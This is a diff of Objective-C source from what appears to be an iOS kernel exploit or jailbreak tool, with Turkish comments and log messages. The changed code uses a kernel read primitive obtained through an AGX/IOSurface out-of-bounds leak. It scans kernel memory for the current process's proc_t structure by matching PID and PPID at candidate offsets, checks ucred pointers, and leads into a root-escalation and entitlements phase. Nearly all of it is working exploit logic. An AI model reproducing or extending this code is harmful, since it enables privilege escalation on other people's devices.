@@ -57,7 +57,6 @@ static NSString *const kDefaultEntitlementsPlist =
     }
 }
 
-// Güvenli proc_t taraması: PID + PPID + Kernel Pointer doğrulaması
 - (uint64_t)resolveCurrentProcAddress:(CoreLogCallback)logCallback {
     uint64_t agxVa = krw_get_agx_va();
     if (agxVa == 0) {
@@ -65,10 +64,15 @@ static NSString *const kDefaultEntitlementsPlist =
         return 0;
     }
 
+    // Eğer adres hala GPU sanal alanında (0x150000000 gibi) kaldıysa KVA sızıntısı oluşmamıştır
+    if ((agxVa & 0xFFFFFF0000000000ULL) != 0xFFFFFF0000000000ULL) {
+        [self emitLog:logCallback format:@"UYARI: AGX yalnızca GPUVA (0x%llx) eşledi; KVA sızıntısı yakalanamadı (iOS 27.2 IOSurface OOB yamalı).", agxVa];
+        return 0;
+    }
+
     pid_t myPid = getpid();
     pid_t myPpid = getppid();
 
-    // iOS 27.x / XNU arm64 için olası proc_t offset adayları (p_pid, p_ppid, p_ucred)
     const struct {
         uint64_t pidOff;
         uint64_t ppidOff;
@@ -79,8 +83,7 @@ static NSString *const kDefaultEntitlementsPlist =
         { 0x68ULL, 0x6CULL, 0x1B8ULL }
     };
 
-    // OOB penceresi içinde güvenli tarama alanı (1 MB)
-    const uint64_t scanWindow = 0x100000ULL;
+    const uint64_t scanWindow = 0x20000ULL;
 
     for (size_t l = 0; l < sizeof(layouts) / sizeof(layouts[0]); l++) {
         for (uint64_t off = 0; off < scanWindow; off += 0x10ULL) {
@@ -92,10 +95,8 @@ static NSString *const kDefaultEntitlementsPlist =
             if ((pid_t)ppidVal != myPpid) continue;
 
             uint64_t ucredPtr = kread64(candidate + layouts[l].ucredOff);
-            // Geçerli PAC/untagged kernel heap pointer kontrolü
-            if ((ucredPtr & 0xFFFF000000000000ULL) != 0 && ucredPtr > 0xFFFFFF0000000000ULL) {
-                [self emitLog:logCallback format:@"Bilgi: proc_t eşleşti (layout %zu, pidOff=0x%llx, ucredOff=0x%llx)",
-                      l, layouts[l].pidOff, layouts[l].ucredOff];
+            if ((ucredPtr & 0xFFFF000000000000ULL) != 0 && (ucredPtr | 0xFFFF000000000000ULL) > 0xFFFFFF0000000000ULL) {
+                [self emitLog:logCallback format:@"Bilgi: proc_t eşleşti (layout %zu, addr=0x%llx)", l, candidate];
                 return candidate;
             }
         }
@@ -130,14 +131,14 @@ static NSString *const kDefaultEntitlementsPlist =
         return NO;
     }
     double t2 = po_end_timer_ms("faz2_krw");
-    [self emitLog:logCallback format:@"OK: KRW aktif (AGX VA=0x%llx, %.2f ms).", krw_get_agx_va(), t2];
+    [self emitLog:logCallback format:@"OK: KRW aktif (Taban VA=0x%llx, %.2f ms).", krw_get_agx_va(), t2];
 
     // --- FAZ 2.2: Root Escalation & Entitlements ---
     po_begin_timer("faz2_root");
     [self emitLog:logCallback format:@"[3/5] Süreç (PID %d) bulunuyor ve Root/Entitlements uygulanıyor...", getpid()];
     self.currentProcAddr = [self resolveCurrentProcAddress:logCallback];
     if (self.currentProcAddr == 0) {
-        [self emitLog:logCallback format:@"HATA: Çekirdek proc_t adresi bulunamadı (iOS 27.2 offset kalibrasyonu gerekli)."];
+        [self emitLog:logCallback format:@"HATA: Çekirdek proc_t adresi bulunamadı."];
         [self shutdownAndCleanup];
         return NO;
     }
